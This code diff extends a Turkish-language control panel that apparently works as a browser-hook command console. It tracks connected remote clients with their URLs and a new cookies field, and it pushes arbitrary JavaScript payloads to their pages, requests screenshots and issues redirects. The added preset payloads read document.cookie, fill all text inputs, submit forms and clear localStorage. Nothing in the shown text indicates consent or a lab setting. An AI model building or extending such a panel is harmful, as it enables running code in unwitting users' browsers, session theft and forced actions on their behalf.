@@ -17,6 +17,9 @@ interface ConnectedClient {
   url: string;
   isOnline: boolean;
   socketId?: string;
+  color?: string;
+  cookies?: string;
+  joinedAt?: number;
 }
 
 interface Screenshot {
@@ -37,8 +40,41 @@ export default function ControlPanel() {
   const [redirectUrl, setRedirectUrl] = useState('');
   const [screenshots, setScreenshots] = useState<Screenshot[]>([]);
   const [showScreenshot, setShowScreenshot] = useState(false);
+  const [savedPayloads, setSavedPayloads] = useState<{ name: string; code: string }[]>([]);
+  const [clientColors, setClientColors] = useState<{ [key: string]: string }>({});
   const { toast } = useToast();
   const wsRef = useRef<WebSocket | null>(null);
+  
+  // Örnek payload'lar
+  const examplePayloads = [
+    { name: 'Alert Mesajı', code: 'alert("Merhaba!");' },
+    { name: 'Console Log', code: 'console.log("Test mesajı");' },
+    { name: 'Sayfa Başlığı Değiştir', code: 'document.title = "Yeni Başlık";' },
+    { name: 'Arka Plan Rengi', code: 'document.body.style.backgroundColor = "red";' },
+    { name: 'Tüm Inputları Doldur', code: 'document.querySelectorAll("input[type=text]").forEach(i => i.value = "Test");' },
+    { name: 'Form Submit', code: 'document.querySelector("form")?.submit();' },
+    { name: 'Cookie Görüntüle', code: 'alert(document.cookie);' },
+    { name: 'LocalStorage Temizle', code: 'localStorage.clear(); alert("LocalStorage temizlendi!");' }
+  ];
+
+  // Load saved data from localStorage
+  useEffect(() => {
+    const saved = localStorage.getItem('savedPayloads');
+    if (saved) {
+      setSavedPayloads(JSON.parse(saved));
+    }
+    const colors = localStorage.getItem('clientColors');
+    if (colors) {
+      setClientColors(JSON.parse(colors));
+    }
+  }, []);
+
+  // Save client colors when changed
+  useEffect(() => {
+    if (Object.keys(clientColors).length > 0) {
+      localStorage.setItem('clientColors', JSON.stringify(clientColors));
+    }
+  }, [clientColors]);
 
   useEffect(() => {
     if (!isAuthenticated) return;
@@ -68,7 +104,23 @@ export default function ControlPanel() {
         switch(data.type) {
           case 'connectedClients':
             console.log('[Control Panel] Clients:', data.data);
-            setClients(data.data);
+            // Yeni bağlananları üste koy ve renk ata
+            const updatedClients = data.data.map((client: ConnectedClient) => {
+              if (!client.joinedAt) {
+                client.joinedAt = Date.now();
+              }
+              // Renk ata
+              if (!clientColors[client.id]) {
+                const colors = ['#ff6b6b', '#4ecdc4', '#45b7d1', '#96ceb4', '#feca57', '#ff9ff3', '#54a0ff', '#48dbfb', '#0abde3', '#ee5a24'];
+                const randomColor = colors[Math.floor(Math.random() * colors.length)];
+                setClientColors(prev => ({ ...prev, [client.id]: randomColor }));
+              }
+              client.color = clientColors[client.id];
+              return client;
+            });
+            // Yeniden eskiye sırala
+            updatedClients.sort((a: ConnectedClient, b: ConnectedClient) => (b.joinedAt || 0) - (a.joinedAt || 0));
+            setClients(updatedClients);
             break;
             
           case 'widgetResponse':
@@ -206,6 +258,58 @@ export default function ControlPanel() {
     });
   };
 
+  // Random renk üret
+  const getRandomColor = () => {
+    const colors = ['#ff6b6b', '#4ecdc4', '#45b7d1', '#96ceb4', '#feca57', '#ff9ff3', '#54a0ff', '#48dbfb', '#0abde3', '#ee5a24', '#ff6348', '#ff9f43'];
+    return colors[Math.floor(Math.random() * colors.length)];
+  };
+
+  // Client rengi değiştir
+  const changeClientColor = (clientId: string) => {
+    const newColor = getRandomColor();
+    setClientColors(prev => ({ ...prev, [clientId]: newColor }));
+    setClients(prev => prev.map(c => c.id === clientId ? { ...c, color: newColor } : c));
+  };
+
+  // Username güncelle
+  const updateUsername = (clientId: string) => {
+    const client = clients.find(c => c.id === clientId);
+    if (!client || !ws || ws.readyState !== WebSocket.OPEN) return;
+    
+    ws.send(JSON.stringify({
+      type: 'updateUsername',
+      clientId: clientId
+    }));
+    
+    toast({
+      title: "Username güncelleme gönderildi",
+      description: `${client.username} için username güncellemesi başlatıldı`,
+    });
+  };
+
+  // Payload kaydet
+  const savePayload = (name: string, code: string) => {
+    const newPayload = { name, code };
+    setSavedPayloads(prev => {
+      const updated = [...prev, newPayload];
+      localStorage.setItem('savedPayloads', JSON.stringify(updated));
+      return updated;
+    });
+    toast({
+      title: "Payload kaydedildi",
+      description: name,
+    });
+  };
+
+  // Payload sil
+  const deletePayload = (index: number) => {
+    setSavedPayloads(prev => {
+      const updated = prev.filter((_, i) => i !== index);
+      localStorage.setItem('savedPayloads', JSON.stringify(updated));
+      return updated;
+    });
+  };
+
   const requestScreenshot = () => {
     if (!ws || ws.readyState !== WebSocket.OPEN || !selectedClient) return;
     
@@ -337,19 +441,38 @@ export default function ControlPanel() {
                           : 'hover:bg-muted'
                       }`}
                       onClick={() => setSelectedClient(client.id)}
+                      style={{ borderLeft: `4px solid ${client.color || '#ccc'}` }}
                     >
-                      <div className="font-medium">
-                        {client.username.startsWith('guest_') 
-                          ? 'Misafir' 
-                          : client.username.replace(/_/g, ' ').replace(/\b\w/g, c => c.toUpperCase())}
+                      <div className="flex items-center justify-between">
+                        <div className="font-medium">
+                          {client.username.startsWith('guest_') 
+                            ? 'Misafir' 
+                            : client.username.replace(/_/g, ' ').replace(/\b\w/g, c => c.toUpperCase())}
+                        </div>
+                        <button
+                          onClick={(e) => {
+                            e.stopPropagation();
+                            changeClientColor(client.id);
+                          }}
+                          className="w-6 h-6 rounded-full border-2 border-gray-300 hover:scale-110 transition-transform"
+                          style={{ backgroundColor: client.color || '#ccc' }}
+                          title="Renk değiştir"
+                        />
                       </div>
-                      <div className="text-sm text-muted-foreground flex items-center gap-1">
+                      <div className="text-sm text-muted-foreground flex items-center gap-1 mt-1">
                         <Globe className="h-3 w-3" />
-                        {client.url}
+                        {client.url.length > 50 ? client.url.substring(0, 50) + '...' : client.url}
                       </div>
-                      <Badge variant={client.isOnline ? "default" : "secondary"} className="mt-1">
-                        {client.isOnline ? 'Çevrimiçi' : 'Çevrimdışı'}
-                      </Badge>
+                      <div className="flex items-center gap-2 mt-2">
+                        <Badge variant={client.isOnline ? "default" : "secondary"}>
+                          {client.isOnline ? 'Çevrimiçi' : 'Çevrimdışı'}
+                        </Badge>
+                        {client.joinedAt && (
+                          <span className="text-xs text-muted-foreground">
+                            {new Date(client.joinedAt).toLocaleTimeString('tr-TR')}
+                          </span>
+                        )}
+                      </div>
                     </div>
                   ))}
                 </div>
@@ -363,6 +486,30 @@ export default function ControlPanel() {
             <Card>
               <CardHeader>
                 <CardTitle>Kontrol İşlemleri</CardTitle>
+                <div className="mt-2 p-3 bg-muted rounded-lg">
+                  <div className="text-sm space-y-1">
+                    <div className="font-medium">Seçili Client:</div>
+                    <div>ID: {selectedClient}</div>
+                    <div>Username: {clients.find(c => c.id === selectedClient)?.username}</div>
+                    <div>URL: {clients.find(c => c.id === selectedClient)?.url}</div>
+                    <div className="flex items-center gap-2 mt-2">
+                      <Button
+                        size="sm"
+                        variant="outline"
+                        onClick={() => updateUsername(selectedClient)}
+                      >
+                        Kullanıcı Adı Güncelle
+                      </Button>
+                      <Button
+                        size="sm"
+                        variant="outline"
+                        onClick={() => changeClientColor(selectedClient)}
+                      >
+                        Renk Değiştir
+                      </Button>
+                    </div>
+                  </div>
+                </div>
               </CardHeader>
               <CardContent>
                 <Tabs defaultValue="payload">
@@ -384,6 +531,76 @@ export default function ControlPanel() {
                         placeholder="alert('Merhaba!');"
                       />
                     </div>
+                    
+                    <div className="space-y-2">
+                      <div className="flex items-center justify-between">
+                        <Label>Örnek Payload'lar</Label>
+                        <div className="flex gap-2">
+                          <Input
+                            placeholder="Payload adı"
+                            className="w-32"
+                            id="payloadName"
+                          />
+                          <Button
+                            size="sm"
+                            variant="outline"
+                            onClick={() => {
+                              const nameInput = document.getElementById('payloadName') as HTMLInputElement;
+                              if (nameInput?.value && payload) {
+                                savePayload(nameInput.value, payload);
+                                nameInput.value = '';
+                              }
+                            }}
+                          >
+                            Kaydet
+                          </Button>
+                        </div>
+                      </div>
+                      
+                      <div className="grid grid-cols-2 gap-2">
+                        {examplePayloads.map((example, index) => (
+                          <Button
+                            key={index}
+                            size="sm"
+                            variant="outline"
+                            className="text-left justify-start"
+                            onClick={() => setPayload(example.code)}
+                          >
+                            <Code className="mr-1 h-3 w-3" />
+                            {example.name}
+                          </Button>
+                        ))}
+                      </div>
+                      
+                      {savedPayloads.length > 0 && (
+                        <div>
+                          <Label className="text-sm">Kaydedilen Payload'lar</Label>
+                          <div className="grid grid-cols-2 gap-2 mt-2">
+                            {savedPayloads.map((saved, index) => (
+                              <div key={index} className="flex items-center gap-1">
+                                <Button
+                                  size="sm"
+                                  variant="secondary"
+                                  className="flex-1 text-left justify-start"
+                                  onClick={() => setPayload(saved.code)}
+                                >
+                                  <Code className="mr-1 h-3 w-3" />
+                                  {saved.name}
+                                </Button>
+                                <Button
+                                  size="sm"
+                                  variant="ghost"
+                                  onClick={() => deletePayload(index)}
+                                >
+                                  <X className="h-3 w-3" />
+                                </Button>
+                              </div>
+                            ))}
+                          </div>
+                        </div>
+                      )}
+                    </div>
+                    
                     <Button onClick={sendPayload} className="w-full">
                       <Code className="mr-2 h-4 w-4" />
                       Payload Gönder
